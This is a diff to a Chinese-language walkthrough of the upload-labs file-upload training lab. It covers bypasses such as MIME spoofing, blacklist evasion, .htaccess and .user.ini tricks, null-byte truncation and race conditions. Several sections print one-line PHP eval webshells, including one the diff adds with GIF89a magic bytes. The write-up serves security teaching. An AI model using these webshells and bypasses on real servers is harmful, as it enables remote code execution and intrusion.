@@ -33,8 +33,8 @@ MIME 校验（Content-Type）
 ```
 
 **做题顺序**：
-1. 先传一个 `.php`，看返回什么。
-2. 用`?action=show_code`查看源码 ，或者打开本地源码查看，进行审计分析。
+1. 找到上传点，先传一个 `.php`，看返回什么。
+2. 查看源码，或者打开本地源码查看，进行审计分析。
 3. 根据校验层选绕过，不要盲目尝试。
 4. 上传成功后，确认文件真实路径和是否可解析执行。
 
@@ -74,7 +74,7 @@ MIME 校验（Content-Type）
 
 
 ### 1. 3 常涉及函数
-做题过程中总结出以下常使用的函数，可以进行以下了解，帮助更好的审计分析源码
+做题过程中总结出以下常使用的函数，可以了解一下，能帮助我们更好的审计分析源码
 
 | 函数/变量                                     | 作用             | 参数/返回值要点                                |
 | ----------------------------------------- | -------------- | --------------------------------------- |
@@ -120,21 +120,17 @@ MIME 校验（Content-Type）
 
 ### Pass-01 前端 JS 校验
 
-**考点**：校验只在前端，服务端没有校验。
+**考点**：只在前端校验，服务端没有校验。
 
-直接上传 `.php`，浏览器弹窗提示类型不允许；查看页面源码能看到 JS 的 `checkFile()`。三种绕过：
-
-1. 浏览器设置里禁用 JavaScript（最简单）。
+直接上传 `.php`，浏览器弹窗提示类型不允许；查看页面源码能看到 JS 的 `checkFile()`。绕过方式：
+1. 浏览器设置里禁用 JavaScript。
 2. 把 `shell.php` 改成 `shell.jpg` 上传，Burp 抓包把文件名改回 `shell.php`。
-3. 给 JS 打断点，改 `whitelist` 数组（炫技，不常用）。
 
 ![图01](images/01.png)
 
 ![图02](images/02.png)
 
-上传成功后页面回显图片，右键“在新标签页打开”，访问到 `.php` 就会执行：
-
-![图03](images/03.png)
+上传成功后页面回显图片，右键图片“在新标签页打开”，访问到 `.php` 就会执行：
 
 ![图04](images/04.png)
 
@@ -160,18 +156,12 @@ if (isset($_POST['submit'])) {
 
 ### Pass-02 MIME 类型校验
 
-**考点**：服务端只信 `$_FILES['upload_file']['type']`，也就是 multipart 里的 `Content-Type`。
+**考点**：服务端只信 `$_FILES['upload_file']['type']`，也就是 `Content-Type`，这个字段用户可以进行修改，不可信。
 
-上传 `.php` 提示“文件类型不正确”；Burp 抓包，把**文件 part** 的 `Content-Type` 改成 `image/jpeg` / `image/png` / `image/gif` 即可。注意不要改到 HTTP 请求头里的 `Content-Type: multipart/form-data`。
-
-![图05](images/05.png)
-
+上传 `.php` 提示“文件类型不正确”；Burp 抓包，把**文件 part** 的 `Content-Type` 改成 `image/jpeg` / `image/png` / `image/gif` 中的任何一个即可。注意不要改到 HTTP 请求头里的 `Content-Type: multipart/form-data`。
 ![图06](images/06.png)
 
 发包后浏览器还会自动发一个 GET 去加载图片，放行即可；图片打不开是正常的，拿到路径后用蚁剑连接。
-
-![图07](images/07.png)
-
 ![图08](images/08.png)
 
 **源码**：
@@ -186,7 +176,7 @@ if (($_FILES['upload_file']['type'] == 'image/jpeg')
 }
 ```
 
-`type` 由客户端 multipart 决定，可伪造，不能作为安全依据。
+`type` 由客户端决定，可伪造，不能作为安全依据。
 
 ### Pass-03 黑名单只含 php
 
@@ -206,9 +196,9 @@ if (!in_array($file_ext, $deny_ext)) {
 }
 ```
 
-可以试 `.phtml`、`.php3`、`.php4`、`.php5`、`.pht`、`.phtm`、`.phar` 等。
+逐个尝试 `.phtml`、`.php3`、`.pht`、`.phtm`、`.phar` 等。
 
-> 注意：这些后缀能不能被解析，取决于 Apache 的 `AddHandler`/`AddType` 配置；Nginx 默认不认。靶场是故意配的，现实里不要想当然。
+> 注意：这些后缀能不能被解析，取决于 Apache 的 `AddHandler`/`AddType` 配置；Nginx 默认不解析。
 
 ![图09](images/09.png)
 
@@ -216,36 +206,31 @@ if (!in_array($file_ext, $deny_ext)) {
 
 ### Pass-04 黑名单 + `.htaccess`
 
-**考点**：黑名单过滤了常见后缀，但没过滤 `.htaccess`，且上传目录允许 `.htaccess` 生效（`AllowOverride All`）。
+**考点**：黑名单过滤了常见后缀，但没过滤 `.htaccess`，且上传目录允许 `.htaccess` 生效。
 
 `.htaccess` 是 Apache 的目录级配置，只在 Apache + `AllowOverride All` 下生效，Nginx 不识别。常用写法：
 
 ```apache
-# 把 .jpg 当 PHP 解析
+# 把.jpg当PHP解析
 AddType application/x-httpd-php .jpg
 
-# 绑定 PHP 处理器（老 PHP 5 常用）
+# 绑定PHP处理器（老PHP5）
 AddHandler php5-script .jpg
 
-# 当前目录所有文件都交给 PHP（危险，谨慎）
+# 当前目录所有文件都交给PHP
 SetHandler application/x-httpd-php
 ```
 
 步骤：
-
 1. 上传内容为 `AddType application/x-httpd-php .jpg` 的 `.htaccess`。
-2. 上传 `shell.jpg`（内容是一句话木马）。
-3. 访问 `upload/shell.jpg`，会被当 PHP 执行。
+2. 上传 `shell.jpg`，最好用图片马，也可以只改后缀为.jpg。
+3. 访问 `upload/shell.jpg`，被当 PHP 执行。
 
 ![图10](images/10.png)
 
 ![图12](images/12.png)
 
-**补充**：源码黑名单里 `php1` 没有带点（写成了 `php1` 而不是 `.php1`），所以直接传 `.php1` 也可能过；这是黑名单书写错误，不是通用技巧。
-
-![图13](images/13.png)
-
-`%00` 截断也可尝试（PHP < 5.3.4、`magic_quotes_gpc=Off`），但本机 PHP 5.5.9 不行。
+也可尝试`%00` 截断（PHP < 5.3.4、`magic_quotes_gpc=Off`），但本机 PHP 5.5.9 不行。
 
 ### Pass-05 黑名单包含 `.htaccess`，用 `.user.ini`
 
@@ -268,38 +253,26 @@ auto_append_file=shell.jpg
 1. 上传 `.user.ini`，内容 `auto_prepend_file=shell.jpg`。
 2. 上传 `shell.jpg`（一句话木马）。
 3. 等 5 分钟，访问同目录下任意 `.php` 文件，触发自动包含。
-
-![图14](images/14.png)
-
-![图15](images/15.png)
-
 ![图16](images/16.png)
 
-**一句话总结**：黑名单禁了 `.htaccess` → 没随机重命名 → 传 `.user.ini` 配自动包含 → 传图片马 → 等 5 分钟 → 访问同目录 PHP 触发。
+**总结**：黑名单禁了 `.htaccess` → 没随机重命名 → 传 `.user.ini` 配自动包含 → 传图片马 → 等 5 分钟 → 访问同目录 PHP 触发。
 
 ### Pass-06 大小写绕过
 
-**考点**：代码没有 `strtolower()`，黑名单只写小写。
-
+**考点**：代码没有 `strtolower()`，且黑名单只写小写。
 上传 `shell.PHp`、`shell.PHp5` 等。Windows 文件系统不区分大小写，Apache 也按 `.php` 解析；Linux 下要看 Apache 配置是否大小写敏感。
 
 ![图17](images/17.png)
 
 ### Pass-07 文件名末尾空格
 
-**考点**：没有 `trim()`；Windows 会去掉文件名末尾的空格/点。
-
-Burp 抓包，把文件名改成 `shell.php `（末尾一个空格）。Windows 落盘为 `shell.php`，Linux 会保留空格。
-
-![图18](images/18.png)
+**考点**：没有 `trim()`；Windows 会自动去掉文件名末尾的空格/点。Burp 抓包，把文件名改成 `shell.php `（末尾一个空格）。Windows 落盘为 `shell.php`，Linux 会保留空格。
 
 ![图19](images/19.png)
 
-![图20](images/20.png)
-
 ### Pass-08 文件名末尾加点
 
-**考点**：没有 `deldot()`；Windows 会去掉末尾的点。
+**考点**：没有 `deldot()`；Windows 会自动去掉末尾的点。
 
 抓包改文件名 `shell.php.`，Windows 落盘 `shell.php`。
 
@@ -317,13 +290,9 @@ Burp 抓包，把文件名改成 `shell.php `（末尾一个空格）。Windows 
 
 ![图24](images/24.png)
 
-![图25](images/25.png)
-
-![图26](images/26.png)
-
 ### Pass-10 `. .` 与 `deldot`
 
-**考点**：`deldot()` 只删最后一个点，配合 `trim()` 去空格，仍然能留下一个点。
+**考点**：`deldot()` 函数只删最后一个点，配合 `trim()` 去空格，仍然能留下一个点。
 
 ```php
 function deldot($s){
@@ -347,7 +316,7 @@ function deldot($s){
 
 ### Pass-11 双写绕过
 
-**考点**：`str_ireplace($deny_ext, "", $file_name)` 只替换一次，不递归。
+**考点**：`str_ireplace($deny_ext, "", $file_name)` 只替换一次，不递归，i代表忽略大小写的意思。
 
 ```php
 $deny_ext = array("php","php5","php4","php3","php2","html","htm","phtml","pht",
@@ -361,7 +330,7 @@ $file_name = str_ireplace($deny_ext, "", $file_name);
 
 ### Pass-12 `%00` 截断（GET 路径）
 
-**考点**：保存路径来自 `$_GET['save_path']`，PHP < 5.3.4 时空字节截断。
+**考点**：保存路径来自 `$_GET['save_path']`，PHP < 5.3.4 时，利用空字节截断。
 
 ```php
 $ext_arr = array('jpg','png','gif');
@@ -380,19 +349,16 @@ if (in_array($file_ext, $ext_arr)) {
 
 ![图31](images/31.png)
 
-> 条件：PHP < 5.3.4、`magic_quotes_gpc=Off`。PHP 5.5.9 已经修复，不要死磕。
-
+> 条件：PHP < 5.3.4、`magic_quotes_gpc=Off`。
 ### Pass-13 `%00` 截断（POST 请求体）
 
 **考点**：和 Pass-12 一样，但路径来自 `$_POST['save_path']`，POST 不会自动 URL 解码。
 
-抓包把 `save_path` 写成 `../upload/shell.php%00`，然后在 Burp 里选中 `%00`，右键 `Convert selection → URL → URL-decode`，把它变成真正的空字节；或者直接在 Hex 里把 `25 30 30` 改成 `00`。
+抓包把 `save_path` 写成 `../upload/shell.php%00`，然后在 Burp 里选中 `%00`，右键 `Convert selection → URL → URL-decode`，把它变成真正的空字节；或者直接在 Hex 里把 `25 30 30` 改成 `00`。访问时访问shell.php
 
 ![图32](images/32.png)
 
 ![图33](images/33.png)
-
-![图34](images/34.png)
 
 ### Pass-14 只检查前两个字节
 
@@ -427,15 +393,13 @@ function getReailFileType($filename){
 ```bash
 copy /b 1.jpg + shell.php shell.jpg
 ```
-
 或用 010 Editor 把 PHP 代码追加到图片末尾。
-
-![图35](images/35.png)
-
+最简单的还是直接在一句话木马前加个GIF89a：
+```php
+GIF89a
+<?php @eval($_GET["cmd"]);>
+```
 ![图36](images/36.png)
-
-![图37](images/37.png)
-
 上传后拿到路径，再用靶场根目录的 `include.php` 包含：
 
 ```php
@@ -478,19 +442,15 @@ switch ($image_type) {
 ```
 
 需要开启 `php_exif` 扩展（小皮面板里勾选，重启）。
-
 最简木马：直接在 PHP 代码前加 `GIF89a`，Burp 改包：
 
 ```text
 GIF89a
 <?php @eval($_POST['cmd']);?>
 ```
+![图42](images/42.png)
 
 上传后 `include.php?file=upload/xxx.gif` 执行。
-
-![图41](images/41.png)
-
-![图42](images/42.png)
 
 ### Pass-17 二次渲染
 
@@ -533,20 +493,20 @@ GIF 结构：
 2. 用 010 Editor 对比原图和渲染图（Tools → Compare Files），找**未变区域**，通常就是GCT。
 3. 在原图的GCT区域写入payload，重新上传。
 4. 下载新渲染图，确认 `<?php` 还在，且后面的字节是连续的代码。
-5. `include.php?file=upload/<新rand>.gif` 执行。
+5. `include.php?file=upload/新文件名.gif` 执行。
 
 ![二次渲染对比](images/17-render-1.png)
 
 ![二次渲染执行](images/17-render-2.png)
 
 **坑点**：
-1. **`short_open_tag=On`**：如果 GIF 二进制里恰好有 `3C 3F`（`<?`），PHP 会把后面的二进制当 PHP 解析，报 `Unexpected character in input: '' (ASCII=23)`。解决：`php.ini` 里 `short_open_tag=Off`，重启 Apache；或者换一张二进制里没有 `<?` 的图。
+ **`short_open_tag=On`**：如果 GIF 二进制里恰好有 `3C 3F`（`<?`），PHP 会把后面的二进制当 PHP 解析，报 `Unexpected character in input: '' (ASCII=23)`。解决：`php.ini` 里 `short_open_tag=Off`，重启 Apache；或者换一张二进制里没有 `<?` 的图。
 
 PNG/JPG比较麻烦，推荐使用GIF。
 
 
 ### Pass-18 条件竞争（先 move 后 unlink）
-**考点**：文件先落到服务器，再判断后缀；不合规才 `unlink`。在 `move` 和 `unlink` 之间访问文件即可执行。
+**考点**：文件先落到服务器，再判断后缀；不合规才 `unlink`。在 `move` 和 `unlink` 之间有时间差，只要在文件被删除之前访问文件即可执行。
 ```php
 $ext_arr = array('jpg','png','gif');
 $file_name = $_FILES['upload_file']['name'];
@@ -609,7 +569,7 @@ def grabber():
 
 要点：
 
-- 访问线程要**多于**上传线程；窗口只有毫秒级。
+- 访问线程要**多于**上传线程，时间窗口很短，只有访问多于上传才能提高命中率。
 - 命中一次就够：payload 里直接写一个持久 `pwn.php`，避免只拿到一次执行。
 - 用 `b"HIT42" in r.content`，不要只看状态码。
 
@@ -808,7 +768,7 @@ Pass-17 条件竞争和Pass-17二次渲染同时出现，一个是 Docker/旧版
 
 ---
 
-## 8. 参考
+## 8. 参考资源
 
 - [upload-labs GitHub](https://github.com/c0ny1/upload-labs)
 - [PortSwigger: File upload vulnerabilities](https://portswigger.net/web-security/file-upload)
